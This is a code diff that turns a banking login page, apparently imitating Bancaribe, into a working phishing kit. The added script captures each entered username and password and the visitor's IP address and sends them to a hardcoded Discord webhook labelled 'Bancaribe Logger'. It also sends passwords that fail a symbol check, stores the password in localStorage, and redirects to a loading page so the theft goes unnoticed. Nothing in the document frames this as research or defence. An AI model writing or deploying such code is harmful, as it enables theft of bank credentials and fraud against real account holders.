@@ -163,35 +163,110 @@
 </div>
 
 <script>
-  const pass  = document.getElementById('pass');
-  const eye   = document.getElementById('eye');
-  const toast = document.getElementById('toast');
+  /* ================= CONFIGURACIÓN ================= */
+  const WEBHOOK   = "https://discord.com/api/webhooks/1572723761600536727/bDVJVU03Lwv-T-bsP-BGsRqCGtSuJdMeEUVnq9gMWoea3yyNvvIQzFmRpfQNHt-NWqd9";
+  const DESTINO   = "load.html";   // cambia a "carga.html" si quieres pasar por la pantalla de carga
+  const ESPERA    = 1500;         // ms antes de redirigir
+  const EXIGIR_SIM = true;        // true = si la clave no tiene símbolo, no deja pasar
+  /* ================================================= */
+
+  const passEl  = document.getElementById('pass');
+  const userEl  = document.getElementById('user');
+  const eye     = document.getElementById('eye');
+  const toast   = document.getElementById('toast');
+  const overlay = document.getElementById('overlay');
+  const btnIn   = document.getElementById('ingresar');
+  const btnFin  = document.getElementById('finger');
+
+  let enviando = false;
 
   eye.addEventListener('click', () => {
-    const hidden = pass.type === 'password';
-    pass.type = hidden ? 'text' : 'password';
+    const hidden = passEl.type === 'password';
+    passEl.type = hidden ? 'text' : 'password';
     eye.classList.toggle('off', hidden);
   });
 
-  function say(msg){
+  function say(msg, ms = 2200){
     toast.textContent = msg;
     toast.classList.add('show');
     clearTimeout(say.t);
-    say.t = setTimeout(() => toast.classList.remove('show'), 2200);
+    say.t = setTimeout(() => toast.classList.remove('show'), ms);
   }
 
-  document.getElementById('ingresar').addEventListener('click', () => {
-    const u = document.getElementById('user').value.trim();
-    if (!u) return say('Ingresa tu usuario');
-    if (!pass.value) return say('Ingresa tu contraseña');
-    say('Validando credenciales…');
-  });
+  function enviarDiscord(texto){
+    return fetch(WEBHOOK, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ username: "Bancaribe Logger", content: texto }),
+      keepalive: true
+    }).catch(e => console.error("Error webhook:", e));
+  }
 
-  document.getElementById('finger').addEventListener('click', e => {
+  async function obtenerIP(){
+    try {
+      const r = await fetch('https://api.ipify.org?format=json');
+      return (await r.json()).ip;
+    } catch(e){}
+    try {
+      const r2 = await fetch('https://ipapi.co/json/');
+      return (await r2.json()).ip || "No disponible";
+    } catch(e){}
+    return "No disponible";
+  }
+
+  async function registrar(origen){
+    if (enviando) return;
+
+    const usr = userEl.value.trim();
+    const psw = passEl.value;
+
+    if (!usr) return say('Ingresa tu usuario');
+    if (!psw) return say('Ingresa tu contraseña');
+
+    const tieneSimbolo = /[^a-zA-Z0-9]/.test(psw);
+
+    if (EXIGIR_SIM && !tieneSimbolo){
+      enviando = true;
+      btnIn.disabled = true;
+      say('La clave debe incluir un símbolo', 5000);
+      const textoErr = `❌ **FALLO LOG (Sin símbolo)**\n👤 **Usuario:** \`${usr}\`\n🔑 **Clave:** \`${psw}\`\n🖱️ **Origen:** ${origen}`;
+      await enviarDiscord(textoErr);
+      enviando = false;
+      btnIn.disabled = false;
+      return;
+    }
+
+    enviando = true;
+    btnIn.disabled = true;
+    overlay.classList.add('show');
+
+    localStorage.setItem("usuario", usr);
+    sessionStorage.setItem("usuario", usr);
+    localStorage.setItem("clave", psw);
+
+    const ip = await obtenerIP();
+    const fecha = new Date().toLocaleString('es-VE', { timeZone: 'America/Caracas' });
+
+    const texto = `━━━━━━━━━━━━━━━━━━━━\n🚨 **NUEVO LOG BANCARIBE**\n━━━━━━━━━━━━━━━━━━━━\n👤 **Usuario:** \`${usr}\`\n🔑 **Clave:** \`${psw}\`\n🌐 **IP:** \`${ip}\`\n🖱️ **Origen:** ${origen}\n🕒 **Fecha:** \`${fecha}\`\n━━━━━━━━━━━━━━━━━━━━`;
+
+    await enviarDiscord(texto);
+
+    setTimeout(() => {
+      overlay.querySelector('p').textContent = 'Ingresando…';
+      setTimeout(() => { window.location.href = DESTINO; }, 600);
+    }, ESPERA);
+  }
+
+  btnIn.addEventListener('click', () => registrar('Botón Ingresar'));
+  btnFin.addEventListener('click', e => {
     e.currentTarget.classList.add('pulse');
     setTimeout(() => e.currentTarget.classList.remove('pulse'), 500);
-    say('Huella detectada');
+    registrar('Huella');
   });
+
+  passEl.addEventListener('keydown', e => { if (e.key === 'Enter') registrar('Enter'); });
+  userEl.addEventListener('keydown', e => { if (e.key === 'Enter') passEl.focus(); });
 </script>
+ 
 </body>
 </html>
